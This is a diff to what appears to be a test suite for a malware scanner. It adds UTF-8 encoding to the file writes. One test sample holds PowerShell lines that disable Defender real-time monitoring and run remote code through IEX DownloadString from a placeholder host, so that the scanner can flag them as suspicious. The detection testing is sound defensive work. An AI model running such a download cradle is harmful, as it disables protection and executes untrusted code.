@@ -44,7 +44,7 @@ def test_detects_eicar(engine, tmp_path):
 
 def test_clean_file(engine, tmp_path):
     f = tmp_path / "hello.txt"
-    f.write_text("ahoj světe")
+    f.write_text("ahoj světe", encoding="utf-8")
     assert engine.scanner.scan_file(str(f)).verdict == "clean"
 
 
@@ -76,6 +76,7 @@ def test_suspicious_powershell(engine, tmp_path):
     f.write_text(
         "Set-MpPreference -DisableRealtimeMonitoring $true\n"
         "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')\n"
+        , encoding="utf-8",
     )
     r = engine.scanner.scan_file(str(f))
     assert r.verdict == "suspicious"
@@ -83,7 +84,7 @@ def test_suspicious_powershell(engine, tmp_path):
 
 def test_benign_powershell(engine, tmp_path):
     f = tmp_path / "zaloha.ps1"
-    f.write_text("Get-ChildItem C:\\Data | Copy-Item -Destination D:\\Zaloha -Recurse\n")
+    f.write_text("Get-ChildItem C:\\Data | Copy-Item -Destination D:\\Zaloha -Recurse\n", encoding="utf-8")
     assert engine.scanner.scan_file(str(f)).verdict == "clean"
 
 
